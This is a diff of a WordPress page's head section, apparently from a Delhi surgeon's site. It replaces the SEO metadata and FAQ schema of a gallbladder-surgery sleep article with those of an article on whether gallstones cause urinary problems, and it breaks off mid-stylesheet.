@@ -1,3 +1,6 @@
+<?php
+// Clean extensionless URL page
+?>
 <!DOCTYPE html>
 <html lang="en" prefix="og: https://ogp.me/ns#">
 <head>
@@ -7,42 +10,43 @@
 		<style>img:is([sizes="auto" i], [sizes^="auto," i]) { contain-intrinsic-size: 3000px 1500px }</style>
 	
 <!-- Search Engine Optimization by Rank Math - https://rankmath.com/ -->
-<title>How to Sleep After Gallbladder Surgery? {Easy Tips}</title>
-<meta name="description" content="This guide will help you understand the best ways to sleep after gallbladder surgery, practical tips for comfort, and when you can resume your normal sleeping positions."/>
+<title>Do Gallstones Cause Urinary Problems? {Doctor Guide}</title>
+<meta name="description" content="Questions like “do gallstones cause urinary problems” are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues."/>
 <meta name="robots" content="follow, index, max-snippet:-1, max-video-preview:-1, max-image-preview:large"/>
-<link rel="canonical" href="/how-to-sleep-after-gallbladder-surgery/" />
+<link rel="canonical" href="/do-gallstones-cause-urinary-problems/" />
 <meta property="og:locale" content="en_US" />
 <meta property="og:type" content="article" />
-<meta property="og:title" content="How to Sleep After Gallbladder Surgery? {Easy Tips}" />
-<meta property="og:description" content="This guide will help you understand the best ways to sleep after gallbladder surgery, practical tips for comfort, and when you can resume your normal sleeping positions." />
-<meta property="og:url" content="https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/" />
+<meta property="og:title" content="Do Gallstones Cause Urinary Problems? {Doctor Guide}" />
+<meta property="og:description" content="Questions like “do gallstones cause urinary problems” are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues." />
+<meta property="og:url" content="https://pawanindralal.com/do-gallstones-cause-urinary-problems/" />
 <meta property="og:site_name" content="Dr. Pawanindra Lal" />
-<meta property="article:tag" content="best sleep position after gallbladder surgery" />
-<meta property="article:tag" content="best way to sleep after gallbladder surgery" />
-<meta property="article:tag" content="can i lay on my side after gallbladder surgery" />
+<meta property="article:tag" content="can gallstones cause blood in urine" />
+<meta property="article:tag" content="can gallstones cause kidney infection" />
+<meta property="article:tag" content="can gallstones cause uti" />
+<meta property="article:tag" content="can gallstones cause uti symptoms" />
+<meta property="article:tag" content="Do Gallstones Cause Urinary Problems" />
 <meta property="article:tag" content="Dr. Pawanindra Lal" />
-<meta property="article:tag" content="Gallbladder Surgery in Delhi" />
-<meta property="article:tag" content="how to sleep after gallbladder surgery" />
-<meta property="article:tag" content="when can i sleep on my right side after gallbladder surgery" />
+<meta property="article:tag" content="Gallbladder Surgeon in Delhi" />
+<meta property="article:tag" content="gallbladder uti symptoms" />
 <meta property="article:section" content="Blog" />
-<meta property="og:updated_time" content="2025-08-28T17:05:36+00:00" />
-<meta property="og:image" content="/wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8.jpeg" />
-<meta property="og:image:secure_url" content="/wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8.jpeg" />
-<meta property="og:image:width" content="1920" />
-<meta property="og:image:height" content="1080" />
-<meta property="og:image:alt" content="How to Sleep After Gallbladder Surgery" />
-<meta property="og:image:type" content="image/jpeg" />
-<meta property="article:published_time" content="2025-08-28T10:29:52+00:00" />
-<meta property="article:modified_time" content="2025-08-28T17:05:36+00:00" />
+<meta property="og:updated_time" content="2025-09-18T09:16:17+00:00" />
+<meta property="og:image" content="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png" />
+<meta property="og:image:secure_url" content="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png" />
+<meta property="og:image:width" content="1024" />
+<meta property="og:image:height" content="1024" />
+<meta property="og:image:alt" content="do gallstones cause urinary problems" />
+<meta property="og:image:type" content="image/png" />
+<meta property="article:published_time" content="2025-09-18T08:45:46+00:00" />
+<meta property="article:modified_time" content="2025-09-18T09:16:17+00:00" />
 <meta name="twitter:card" content="summary_large_image" />
-<meta name="twitter:title" content="How to Sleep After Gallbladder Surgery? {Easy Tips}" />
-<meta name="twitter:description" content="This guide will help you understand the best ways to sleep after gallbladder surgery, practical tips for comfort, and when you can resume your normal sleeping positions." />
-<meta name="twitter:image" content="/wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8.jpeg" />
+<meta name="twitter:title" content="Do Gallstones Cause Urinary Problems? {Doctor Guide}" />
+<meta name="twitter:description" content="Questions like “do gallstones cause urinary problems” are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues." />
+<meta name="twitter:image" content="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png" />
 <meta name="twitter:label1" content="Written by" />
 <meta name="twitter:data1" content="admin09" />
 <meta name="twitter:label2" content="Time to read" />
-<meta name="twitter:data2" content="11 minutes" />
-<script type="application/ld+json" class="rank-math-schema">{"@context":"https://schema.org","@graph":[{"@type":["Organization","Person"],"@id":"https://pawanindralal.com/#person","name":"Dr. Pawanindra Lal","url":"https://pawanindralal.com","email":"profplal@gmail.com","address":{"@type":"PostalAddress","streetAddress":"Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257","addressLocality":"Jasola Vihar","addressRegion":"New Delhi, Delhi","postalCode":"110076"},"logo":{"@type":"ImageObject","@id":"https://pawanindralal.com/#logo","url":"/wp-content/uploads/2021/11/logo-urban-nest.png","contentUrl":"/wp-content/uploads/2021/11/logo-urban-nest.png","caption":"Dr. Pawanindra Lal","inLanguage":"en","width":"167","height":"60"},"telephone":"9891209609","image":{"@id":"https://pawanindralal.com/#logo"}},{"@type":"WebSite","@id":"https://pawanindralal.com/#website","url":"https://pawanindralal.com","name":"Dr. Pawanindra Lal","publisher":{"@id":"https://pawanindralal.com/#person"},"inLanguage":"en"},{"@type":"ImageObject","@id":"/wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8.jpeg","url":"/wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8.jpeg","width":"1920","height":"1080","caption":"How to Sleep After Gallbladder Surgery","inLanguage":"en"},{"@type":"BreadcrumbList","@id":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#breadcrumb","itemListElement":[{"@type":"ListItem","position":"1","item":{"@id":"https://pawanindralal.com","name":"Home"}},{"@type":"ListItem","position":"2","item":{"@id":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/","name":"How to Sleep After Gallbladder Surgery? {Easy Tips}"}}]},{"@type":["WebPage","FAQPage"],"@id":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#webpage","url":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/","name":"How to Sleep After Gallbladder Surgery? {Easy Tips}","datePublished":"2025-08-28T10:29:52+00:00","dateModified":"2025-08-28T17:05:36+00:00","isPartOf":{"@id":"https://pawanindralal.com/#website"},"primaryImageOfPage":{"@id":"/wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8.jpeg"},"inLanguage":"en","breadcrumb":{"@id":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#breadcrumb"},"mainEntity":[{"@type":"Question","url":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#faq-question-1756376824541","name":"How to sleep after Gallbladder Surgery?","acceptedAnswer":{"@type":"Answer","text":"Sleep on your back with your head slightly elevated. This is the best sleep position after gallbladder surgery for comfort and healing."}},{"@type":"Question","url":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#faq-question-1756376844645","name":"Can I lay on my side after Gallbladder surgery?","acceptedAnswer":{"@type":"Answer","text":"Yes, but only after a few days. Start with the left side and use pillows for support. Avoid the right side until healing improves."}},{"@type":"Question","url":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#faq-question-1756376869047","name":"When can I sleep on my right side after Gallbladder surgery?","acceptedAnswer":{"@type":"Answer","text":"Usually after 10\u201314 days, depending on recovery. Ask your doctor before trying this position."}},{"@type":"Question","url":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#faq-question-1756376895750","name":"What is the best way to sleep after Gallbladder surgery?","acceptedAnswer":{"@type":"Answer","text":"The best way to sleep after gallbladder surgery is on your back, or in a semi-reclined position with pillows or a recliner chair."}},{"@type":"Question","url":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#faq-question-1756376916094","name":"Can I sleep on my stomach after Gallbladder surgery?","acceptedAnswer":{"@type":"Answer","text":"No, avoid sleeping on your stomach for at least 4\u20136 weeks, as it puts pressure on your stitches and abdomen."}},{"@type":"Question","url":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#faq-question-1756376944563","name":"Do pillows help after Gallbladder surgery?","acceptedAnswer":{"@type":"Answer","text":"Yes, using wedge or body pillows provides support, prevents rolling, and makes side sleeping more comfortable."}},{"@type":"Question","url":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#faq-question-1756376972174","name":"Why is sleep difficult after Gallbladder surgery?","acceptedAnswer":{"@type":"Answer","text":"Pain, bloating, and discomfort near the incision often make rest hard. Choosing the <strong><a href=\"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/\">best sleep position after gallbladder surgery</a></strong> can help."}}]},{"@type":"Person","@id":"https://pawanindralal.com/author/admin09/","name":"admin09","url":"https://pawanindralal.com/author/admin09/","image":{"@type":"ImageObject","@id":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","url":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","caption":"admin09","inLanguage":"en"},"sameAs":["http://localhost/wordpress_pawanindralal"]},{"@type":"BlogPosting","headline":"How to Sleep After Gallbladder Surgery? {Easy Tips}","keywords":"Gallbladder Surgery","datePublished":"2025-08-28T10:29:52+00:00","dateModified":"2025-08-28T17:05:36+00:00","author":{"@id":"https://pawanindralal.com/author/admin09/","name":"admin09"},"publisher":{"@id":"https://pawanindralal.com/#person"},"description":"This guide will help you understand the best ways to sleep after gallbladder surgery, practical tips for comfort, and when you can resume your normal sleeping positions.","name":"How to Sleep After Gallbladder Surgery? {Easy Tips}","@id":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#richSnippet","isPartOf":{"@id":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#webpage"},"image":{"@id":"/wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8.jpeg"},"inLanguage":"en","mainEntityOfPage":{"@id":"https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/#webpage"}}]}</script>
+<meta name="twitter:data2" content="6 minutes" />
+<script type="application/ld+json" class="rank-math-schema">{"@context":"https://schema.org","@graph":[{"@type":["Organization","Person"],"@id":"https://pawanindralal.com/#person","name":"Dr. Pawanindra Lal","url":"https://pawanindralal.com","email":"profplal@gmail.com","address":{"@type":"PostalAddress","streetAddress":"Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257","addressLocality":"Jasola Vihar","addressRegion":"New Delhi, Delhi","postalCode":"110076"},"logo":{"@type":"ImageObject","@id":"https://pawanindralal.com/#logo","url":"/wp-content/uploads/2021/11/logo-urban-nest.png","contentUrl":"/wp-content/uploads/2021/11/logo-urban-nest.png","caption":"Dr. Pawanindra Lal","inLanguage":"en","width":"167","height":"60"},"telephone":"9891209609","image":{"@id":"https://pawanindralal.com/#logo"}},{"@type":"WebSite","@id":"https://pawanindralal.com/#website","url":"https://pawanindralal.com","name":"Dr. Pawanindra Lal","publisher":{"@id":"https://pawanindralal.com/#person"},"inLanguage":"en"},{"@type":"ImageObject","@id":"/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png","url":"/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png","width":"1024","height":"1024","caption":"do gallstones cause urinary problems","inLanguage":"en"},{"@type":"BreadcrumbList","@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#breadcrumb","itemListElement":[{"@type":"ListItem","position":"1","item":{"@id":"https://pawanindralal.com","name":"Home"}},{"@type":"ListItem","position":"2","item":{"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/","name":"Do Gallstones Cause Urinary Problems? {Doctor Guide}"}}]},{"@type":["WebPage","FAQPage"],"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#webpage","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/","name":"Do Gallstones Cause Urinary Problems? {Doctor Guide}","datePublished":"2025-09-18T08:45:46+00:00","dateModified":"2025-09-18T09:16:17+00:00","isPartOf":{"@id":"https://pawanindralal.com/#website"},"primaryImageOfPage":{"@id":"/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png"},"inLanguage":"en","breadcrumb":{"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#breadcrumb"},"mainEntity":[{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185031872","name":"Do Gallstones directly cause urinary problems?","acceptedAnswer":{"@type":"Answer","text":"No, gallstones affect the gallbladder, not the urinary system. But symptoms may overlap, leading to confusion."}},{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185057178","name":"Can Gallstones cause UTI?","acceptedAnswer":{"@type":"Answer","text":"Gallstones don\u2019t directly cause UTI, but severe infection from gallstones can weaken immunity, making UTIs more likely."}},{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185073107","name":"Can Gallstones cause blood in urine?","acceptedAnswer":{"@type":"Answer","text":"Not directly. Blood in urine is usually due to kidney stones or UTIs. But co-existing conditions may create overlap."}},{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185090078","name":"What is the right treatment for Gallstones?","acceptedAnswer":{"@type":"Answer","text":"Surgery (cholecystectomy) is the most reliable treatment, especially for recurrent symptoms."}},{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185119133","name":"How do I know if my pain is from gallstones or a urinary problem?","acceptedAnswer":{"@type":"Answer","text":"Gallstones cause pain after fatty meals and in the upper abdomen, while urinary problems cause burning urination, frequent urination, or hematuria."}}]},{"@type":"Person","@id":"https://pawanindralal.com/author/admin09/","name":"admin09","url":"https://pawanindralal.com/author/admin09/","image":{"@type":"ImageObject","@id":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","url":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","caption":"admin09","inLanguage":"en"},"sameAs":["http://localhost/wordpress_pawanindralal"]},{"@type":"BlogPosting","headline":"Do Gallstones Cause Urinary Problems? {Doctor Guide}","keywords":"Gallstones","datePublished":"2025-09-18T08:45:46+00:00","dateModified":"2025-09-18T09:16:17+00:00","author":{"@id":"https://pawanindralal.com/author/admin09/","name":"admin09"},"publisher":{"@id":"https://pawanindralal.com/#person"},"description":"Questions like \u201cdo gallstones cause urinary problems\u201d are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues.","name":"Do Gallstones Cause Urinary Problems? {Doctor Guide}","@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#richSnippet","isPartOf":{"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#webpage"},"image":{"@id":"/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png"},"inLanguage":"en","mainEntityOfPage":{"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#webpage"}}]}</script>
 <!-- /Rank Math WordPress SEO plugin -->
 
 <link rel='dns-prefetch' href='//fonts.googleapis.com' />
@@ -50,7 +54,7 @@
 <link href='https://fonts.gstatic.com' crossorigin='anonymous' rel='preconnect' />
 <link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Feed" href="/feed/" />
 <link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Comments Feed" href="/comments/feed/" />
-<link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; How to Sleep After Gallbladder Surgery? {Easy Tips} Comments Feed" href="/how-to-sleep-after-gallbladder-surgery/feed/" />
+<link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Do Gallstones Cause Urinary Problems? {Doctor Guide} Comments Feed" href="/do-gallstones-cause-urinary-problems/feed/" />
 <script>
 window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16.0.1\/72x72\/","ext":".png","svgUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16.0.1\/svg\/","svgExt":".svg","source":{"concatemoji":"\/wp-includes\/js\/wp-emoji-release.min.js?ver=6.8.5"}};
 /*! This file is auto-generated */
@@ -166,8 +170,9 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
 :root{--wp--preset--aspect-ratio--square: 1;--wp--preset--aspect-ratio--4-3: 4/3;--wp--preset--aspect-ratio--3-4: 3/4;--wp--preset--aspect-ratio--3-2: 3/2;--wp--preset--aspect-ratio--2-3: 2/3;--wp--preset--aspect-ratio--16-9: 16/9;--wp--preset--aspect-ratio--9-16: 9/16;--wp--preset--color--black: #000000;--wp--preset--color--cyan-bluish-gray: #abb8c3;--wp--preset--color--white: #ffffff;--wp--preset--color--pale-pink: #f78da7;--wp--preset--color--vivid-red: #cf2e2e;--wp--preset--color--luminous-vivid-orange: #ff6900;--wp--preset--color--luminous-vivid-amber: #fcb900;--wp--preset--color--light-green-cyan: #7bdcb5;--wp--preset--color--vivid-green-cyan: #00d084;--wp--preset--color--pale-cyan-blue: #8ed1fc;--wp--preset--color--vivid-cyan-blue: #0693e3;--wp--preset--color--vivid-purple: #9b51e0;--wp--preset--color--ast-global-color-0: var(--ast-global-color-0);--wp--preset--color--ast-global-color-1: var(--ast-global-color-1);--wp--preset--color--ast-global-color-2: var(--ast-global-color-2);--wp--preset--color--ast-global-color-3: var(--ast-global-color-3);--wp--preset--color--ast-global-color-4: var(--ast-global-color-4);--wp--preset--color--ast-global-color-5: var(--ast-global-color-5);--wp--preset--color--ast-global-color-6: var(--ast-global-color-6);--wp--preset--color--ast-global-color-7: var(--ast-global-color-7);--wp--preset--color--ast-global-color-8: var(--ast-global-color-8);--wp--preset--gradient--vivid-cyan-blue-to-vivid-purple: linear-gradient(135deg,rgba(6,147,227,1) 0%,rgb(155,81,224) 100%);--wp--preset--gradient--light-green-cyan-to-vivid-green-cyan: linear-gradient(135deg,rgb(122,220,180) 0%,rgb(0,208,130) 100%);--wp--preset--gradient--luminous-vivid-amber-to-luminous-vivid-orange: linear-gradient(135deg,rgba(252,185,0,1) 0%,rgba(255,105,0,1) 100%);--wp--preset--gradient--luminous-vivid-orange-to-vivid-red: linear-gradient(135deg,rgba(255,105,0,1) 0%,rgb(207,46,46) 100%);--wp--preset--gradient--very-light-gray-to-cyan-bluish-gray: linear-gradient(135deg,rgb(238,238,238) 0%,rgb(169,184,195) 100%);--wp--preset--gradient--cool-to-warm-spectrum: linear-gradient(135deg,rgb(74,234,220) 0%,rgb(151,120,209) 20%,rgb(207,42,186) 40%,rgb(238,44,130) 60%,rgb(251,105,98) 80%,rgb(254,248,76) 100%);--wp--preset--gradient--blush-light-purple: linear-gradient(135deg,rgb(255,206,236) 0%,rgb(152,150,240) 100%);--wp--preset--gradient--blush-bordeaux: linear-gradient(135deg,rgb(254,205,165) 0%,rgb(254,45,45) 50%,rgb(107,0,62) 100%);--wp--preset--gradient--luminous-dusk: linear-gradient(135deg,rgb(255,203,112) 0%,rgb(199,81,192) 50%,rgb(65,88,208) 100%);--wp--preset--gradient--pale-ocean: linear-gradient(135deg,rgb(255,245,203) 0%,rgb(182,227,212) 50%,rgb(51,167,181) 100%);--wp--preset--gradient--electric-grass: linear-gradient(135deg,rgb(202,248,128) 0%,rgb(113,206,126) 100%);--wp--preset--gradient--midnight: linear-gradient(135deg,rgb(2,3,129) 0%,rgb(40,116,252) 100%);--wp--preset--font-size--small: 13px;--wp--preset--font-size--medium: 20px;--wp--preset--font-size--large: 36px;--wp--preset--font-size--x-large: 42px;--wp--preset--spacing--20: 0.44rem;--wp--preset--spacing--30: 0.67rem;--wp--preset--spacing--40: 1rem;--wp--preset--spacing--50: 1.5rem;--wp--preset--spacing--60: 2.25rem;--wp--preset--spacing--70: 3.38rem;--wp--preset--spacing--80: 5.06rem;--wp--preset--shadow--natural: 6px 6px 9px rgba(0, 0, 0, 0.2);--wp--preset--shadow--deep: 12px 12px 50px rgba(0, 0, 0, 0.4);--wp--preset--shadow--sharp: 6px 6px 0px rgba(0, 0, 0, 0.2);--wp--preset--shadow--outlined: 6px 6px 0px -3px rgba(255, 255, 255, 1), 6px 6px rgba(0, 0, 0, 1);--wp--preset--shadow--crisp: 6px 6px 0px rgba(0, 0, 0, 1);}:root { --wp--style--global--content-size: var(--wp--custom--ast-content-width-size);--wp--style--global--wide-size: var(--wp--custom--ast-wide-width-size); }:where(body) { margin: 0; }.wp-site-blocks > .alignleft { float: left; margin-right: 2em; }.wp-site-blocks > .alignright { float: right; margin-left: 2em; }.wp-site-blocks > .aligncenter { justify-content: center; margin-left: auto; margin-right: auto; }:where(.wp-site-blocks) > * { margin-block-start: 24px; margin-block-end: 0; }:where(.wp-site-blocks) > :first-child { margin-block-start: 0; }:where(.wp-site-blocks) > :last-child { margin-block-end: 0; }:root { --wp--style--block-gap: 24px; }:root :where(.is-layout-flow) > :first-child{margin-block-start: 0;}:root :where(.is-layout-flow) > :last-child{margin-block-end: 0;}:root :where(.is-layout-flow) > *{margin-block-start: 24px;margin-block-end: 0;}:root :where(.is-layout-constrained) > :first-child{margin-block-start: 0;}:root :where(.is-layout-constrained) > :last-child{margin-block-end: 0;}:root :where(.is-layout-constrained) > *{margin-block-start: 24px;margin-block-end: 0;}:root :where(.is-layout-flex){gap: 24px;}:root :where(.is-layout-grid){gap: 24px;}.is-layout-flow > .alignleft{float: left;margin-inline-start: 0;margin-inline-end: 2em;}.is-layout-flow > .alignright{float: right;margin-inline-start: 2em;margin-inline-end: 0;}.is-layout-flow > .aligncenter{margin-left: auto !important;margin-right: auto !important;}.is-layout-constrained > .alignleft{float: left;margin-inline-start: 0;margin-inline-end: 2em;}.is-layout-constrained > .alignright{float: right;margin-inline-start: 2em;margin-inline-end: 0;}.is-layout-constrained > .aligncenter{margin-left: auto !important;margin-right: auto !important;}.is-layout-constrained > :where(:not(.alignleft):not(.alignright):not(.alignfull)){max-width: var(--wp--style--global--content-size);margin-left: auto !important;margin-right: auto !important;}.is-layout-constrained > .alignwide{max-width: var(--wp--style--global--wide-size);}body .is-layout-flex{display: flex;}.is-layout-flex{flex-wrap: wrap;align-items: center;}.is-layout-flex > :is(*, div){margin: 0;}body .is-layout-grid{display: grid;}.is-layout-grid > :is(*, div){margin: 0;}body{padding-top: 0px;padding-right: 0px;padding-bottom: 0px;padding-left: 0px;}a:where(:not(.wp-element-button)){text-decoration: none;}:root :where(.wp-element-button, .wp-block-button__link){background-color: #32373c;border-width: 0;color: #fff;font-family: inherit;font-size: inherit;line-height: inherit;padding: calc(0.667em + 2px) calc(1.333em + 2px);text-decoration: none;}.has-black-color{color: var(--wp--preset--color--black) !important;}.has-cyan-bluish-gray-color{color: var(--wp--preset--color--cyan-bluish-gray) !important;}.has-white-color{color: var(--wp--preset--color--white) !important;}.has-pale-pink-color{color: var(--wp--preset--color--pale-pink) !important;}.has-vivid-red-color{color: var(--wp--preset--color--vivid-red) !important;}.has-luminous-vivid-orange-color{color: var(--wp--preset--color--luminous-vivid-orange) !important;}.has-luminous-vivid-amber-color{color: var(--wp--preset--color--luminous-vivid-amber) !important;}.has-light-green-cyan-color{color: var(--wp--preset--color--light-green-cyan) !important;}.has-vivid-green-cyan-color{color: var(--wp--preset--color--vivid-green-cyan) !important;}.has-pale-cyan-blue-color{color: var(--wp--preset--color--pale-cyan-blue) !important;}.has-vivid-cyan-blue-color{color: var(--wp--preset--color--vivid-cyan-blue) !important;}.has-vivid-purple-color{color: var(--wp--preset--color--vivid-purple) !important;}.has-ast-global-color-0-color{color: var(--wp--preset--color--ast-global-color-0) !important;}.has-ast-global-color-1-color{color: var(--wp--preset--color--ast-global-color-1) !important;}.has-ast-global-color-2-color{color: var(--wp--preset--color--ast-global-color-2) !important;}.has-ast-global-color-3-color{color: var(--wp--preset--color--ast-global-color-3) !important;}.has-ast-global-color-4-color{color: var(--wp--preset--color--ast-global-color-4) !important;}.has-ast-global-color-5-color{color: var(--wp--preset--color--ast-global-color-5) !important;}.has-ast-global-color-6-color{color: var(--wp--preset--color--ast-global-color-6) !important;}.has-ast-global-color-7-color{color: var(--wp--preset--color--ast-global-color-7) !important;}.has-ast-global-color-8-color{color: var(--wp--preset--color--ast-global-color-8) !important;}.has-black-background-color{background-color: var(--wp--preset--color--black) !important;}.has-cyan-bluish-gray-background-color{background-color: var(--wp--preset--color--cyan-bluish-gray) !important;}.has-white-background-color{background-color: var(--wp--preset--color--white) !important;}.has-pale-pink-background-color{background-color: var(--wp--preset--color--pale-pink) !important;}.has-vivid-red-background-color{background-color: var(--wp--preset--color--vivid-red) !important;}.has-luminous-vivid-orange-background-color{background-color: var(--wp--preset--color--luminous-vivid-orange) !important;}.has-luminous-vivid-amber-background-color{background-color: var(--wp--preset--color--luminous-vivid-amber) !important;}.has-light-green-cyan-background-color{background-color: var(--wp--preset--color--light-green-cyan) !important;}.has-vivid-green-cyan-background-color{background-color: var(--wp--preset--color--vivid-green-cyan) !important;}.has-pale-cyan-blue-background-color{background-color: var(--wp--preset--color--pale-cyan-blue) !important;}.has-vivid-cyan-blue-background-color{background-color: var(--wp--preset--color--vivid-cyan-blue) !important;}.has-vivid-purple-background-color{background-color: var(--wp--preset--color--vivid-purple) !important;}.has-ast-global-color-0-background-color{background-color: var(--wp--preset--color--ast-global-color-0) !important;}.has-ast-global-color-1-background-color{background-color: var(--wp--preset--color--ast-global-color-1) !important;}.has-ast-global-color-2-background-color{background-color: var(--wp--preset--color--ast-global-color-2) !important;}.has-ast-global-color-3-background-color{background-color: var(--wp--preset--color--ast-global-color-3) !important;}.has-ast-global-color-4-background-color{background-color: var(--wp--preset--color--ast-global-color-4) !important;}.has-ast-global-color-5-background-color{background-color: var(--wp--preset--color--ast-global-color-5) !important;}.has-ast-global-color-6-background-color{background-color: var(--wp--preset--color--ast-global-color-6) !important;}.has-ast-global-color-7-background-color{background-color: var(--wp--preset--color--ast-global-color-7) !important;}.has-ast-global-color-8-background-color{background-color: var(--wp--preset--color--ast-global-color-8) !important;}.has-black-border-color{border-color: var(--wp--preset--color--black) !important;}.has-cyan-bluish-gray-border-color{border-color: var(--wp--preset--color--cyan-bluish-gray) !important;}.has-white-border-color{border-color: var(--wp--preset--color--white) !important;}.has-pale-pink-border-color{border-color: var(--wp--preset--color--pale-pink) !important;}.has-vivid-red-border-color{border-color: var(--wp--preset--color--vivid-red) !important;}.has-luminous-vivid-orange-border-color{border-color: var(--wp--preset--color--luminous-vivid-orange) !important;}.has-luminous-vivid-amber-border-color{border-color: var(--wp--preset--color--luminous-vivid-amber) !important;}.has-light-green-cyan-border-color{border-color: var(--wp--preset--color--light-green-cyan) !important;}.has-vivid-green-cyan-border-color{border-color: var(--wp--preset--color--vivid-green-cyan) !important;}.has-pale-cyan-blue-border-color{border-color: var(--wp--preset--color--pale-cyan-blue) !important;}.has-vivid-cyan-blue-border-color{border-color: var(--wp--preset--color--vivid-cyan-blue) !important;}.has-vivid-purple-border-color{border-color: var(--wp--preset--color--vivid-purple) !important;}.has-ast-global-color-0-border-color{border-color: var(--wp--preset--color--ast-global-color-0) !important;}.has-ast-global-color-1-border-color{border-color: var(--wp--preset--color--ast-global-color-1) !important;}.has-ast-global-color-2-border-color{border-color: var(--wp--preset--color--ast-global-color-2) !important;}.has-ast-global-color-3-border-color{border-color: var(--wp--preset--color--ast-global-color-3) !important;}.has-ast-global-color-4-border-color{border-color: var(--wp--preset--color--ast-global-color-4) !important;}.has-ast-global-color-5-border-color{border-color: var(--wp--preset--color--ast-global-color-5) !important;}.has-ast-global-color-6-border-color{border-color: var(--wp--preset--color--ast-global-color-6) !important;}.has-ast-global-color-7-border-color{border-color: var(--wp--preset--color--ast-global-color-7) !important;}.has-ast-global-color-8-border-color{border-color: var(--wp--preset--color--ast-global-color-8) !important;}.has-vivid-cyan-blue-to-vivid-purple-gradient-background{background: var(--wp--preset--gradient--vivid-cyan-blue-to-vivid-purple) !important;}.has-light-green-cyan-to-vivid-green-cyan-gradient-background{background: var(--wp--preset--gradient--light-green-cyan-to-vivid-green-cyan) !important;}.has-luminous-vivid-amber-to-luminous-vivid-orange-gradient-background{background: var(--wp--preset--gradient--luminous-vivid-amber-to-luminous-vivid-orange) !important;}.has-luminous-vivid-orange-to-vivid-red-gradient-background{background: var(--wp--preset--gradient--luminous-vivid-orange-to-vivid-red) !important;}.has-very-light-gray-to-cyan-bluish-gray-gradient-background{background: var(--wp--preset--gradient--very-light-gray-to-cyan-bluish-gray) !important;}.has-cool-to-warm-spectrum-gradient-background{background: var(--wp--preset--gradient--cool-to-warm-spectrum) !important;}.has-blush-light-purple-gradient-background{background: var(--wp--preset--gradient--blush-light-purple) !important;}.has-blush-bordeaux-gradient-background{background: var(--wp--preset--gradient--blush-bordeaux) !important;}.has-luminous-dusk-gradient-background{background: var(--wp--preset--gradient--luminous-dusk) !important;}.has-pale-ocean-gradient-background{background: 